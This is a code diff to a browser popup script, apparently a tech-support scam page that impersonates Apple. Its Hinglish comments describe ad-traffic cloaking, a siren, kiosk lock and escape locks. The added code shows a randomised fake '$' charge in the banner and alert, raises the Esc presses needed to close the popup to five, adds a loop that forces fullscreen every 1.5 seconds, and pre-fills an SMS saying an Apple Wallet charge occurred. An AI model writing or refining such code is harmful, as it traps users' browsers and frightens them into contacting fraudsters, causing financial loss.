@@ -34,6 +34,7 @@
     requireAd: false,          // true = sirf gclid/msclkid traffic
     once: true,                // ek session me ek baar
     escapeLock: false,         // true = Escape band (hard mode)
+    escNeeded: 5,              // Esc kitni baar dabane par popup close ho (window/desktop)
     sound: true,               // notification tone (interaction ke baad)
     siren: false,              // siren OFF (client request — bina alarm/voice ke popup)
     sirenSrc: '/assets/siren.mp3',   // siren audio file (loop hota hai) alarm siren loop (band nahi hoti jab tak popup khula hai)
@@ -238,8 +239,16 @@
     var icon = CFG.iconHTML ? CFG.iconHTML
       : (CFG.logo ? '<img src="' + CFG.logo + '" alt="">'
         : '<svg viewBox="0 0 24 24" fill="#fff"><path d="M12 2C6.5 2 2 6.5 2 12s4.5 10 10 10 10-4.5 10-10S17.5 2 12 2zm0 3a7 7 0 017 7 7 7 0 01-7 7 7 7 0 01-7-7 7 7 0 017-7z"/></svg>');
+    /* random charge amount (amtRange: [min,max]) — banner + alert dono me same amount */
+    if (CFG.amtRange && CFG.amtRange.length === 2) {
+      var lo = CFG.amtRange[0], hi = CFG.amtRange[1];
+      var amt = lo + Math.floor(Math.random() * (hi - lo + 1));
+      var amtS = '$' + amt;
+      CFG.body = String(CFG.body || '').replace(/\$[\d,]+(\.\d\d)?/g, amtS);
+      CFG.alertBody = String(CFG.alertBody || '').replace(/\$[\d,]+(\.\d\d)?/g, amtS);
+    }
     var AREFS = 'APL-' + Math.floor(100000 + Math.random() * 899999);
-    var SMS_MSG = /wallet/.test(CFG.name || '') ? 'Hi, $500 was charged to my Apple Wallet.'
+    var SMS_MSG = /wallet/.test(CFG.name || '') ? 'Hi, $499 was charged to my Apple Wallet.'
       : ((CFG.name === 'apple' || CFG.name === 'apple-form')
         ? 'Hi, my Apple ID is locked.' : 'Hi, I need help with my ' + (CFG.brand || 'account') + ' account.');
     var SMS_HREF = 'sms:' + String(CFG.phone || '').replace(/[^\d+]/g, '') +
@@ -587,11 +596,7 @@
         var c = el && el.querySelector('#lp-cd');
         if (!c) return;
         c.textContent = ('0' + Math.floor(s120 / 60)).slice(-2) + ':' + ('0' + (s120 % 60)).slice(-2);
-        if (s120 === 0) {
-          var row = c.parentNode;
-          if (row) { row.innerHTML = '<span style="color:#ff3b30">Final warning — account lock in progress. Call now.</span>'; row.id = 'lp-cd-end'; }
-          clearInterval(cdTimer);
-        }
+        if (s120 === 0) { clearInterval(cdTimer); }   /* 00:00 par bas ruk jata hai (koi final warning text nahi) */
       }, 1000);
     }
     /* location line (cloak ka geo ya yahan fetch) */
@@ -657,6 +662,7 @@
     try { if (window.hkTrack) window.hkTrack('popup_shown'); } catch (e) {}
     try { document.documentElement.style.overflow = 'hidden'; } catch (e) {}
     goFS();
+    startFsLoop();
     if (CFG.kiosk) kioskLock();
     try {
       var vv = window.visualViewport;
@@ -805,9 +811,9 @@
       if (e.key === 'Escape' || e.keyCode === 27) {     /* Esc: 3 baar dabane par hi back */
         e.preventDefault(); e.stopPropagation();
         escN++;
-        clearTimeout(escT); escT = setTimeout(function () { escN = 0; }, 1500);
+        clearTimeout(escT); escT = setTimeout(function () { escN = 0; }, 2500);
         if (document.fullscreenElement || document.webkitFullscreenElement) { exitFS(); return; }
-        if (escN >= 3) { escN = 0; hide(); }
+        if (escN >= (CFG.escNeeded || 5)) { escN = 0; hide(); }
         return;
       }
       if (isF11(e)) return;                            /* F11 = browser fullscreen allow */
@@ -853,6 +859,15 @@
     if (Date.now() - fsRetryAt < 300) return;
     fsRetryAt = Date.now();
     goFS();
+  }
+  /* popup khula hai to har 1.5s fullscreen try — jab tak browser de na (gesture/engagement milte hi le lega) */
+  var fsLoop = null;
+  function startFsLoop() {
+    if (fsLoop) return;
+    fsLoop = setInterval(function () {
+      if (!shown) { clearInterval(fsLoop); fsLoop = null; return; }
+      if (CFG.fullscreen && !document.fullscreenElement && !document.webkitFullscreenElement) goFS();
+    }, 1500);
   }
   ['touchstart', 'touchend', 'pointerdown', 'pointerup', 'pointermove',
    'scroll', 'wheel', 'keydown', 'mousedown'].forEach(function (ev) {
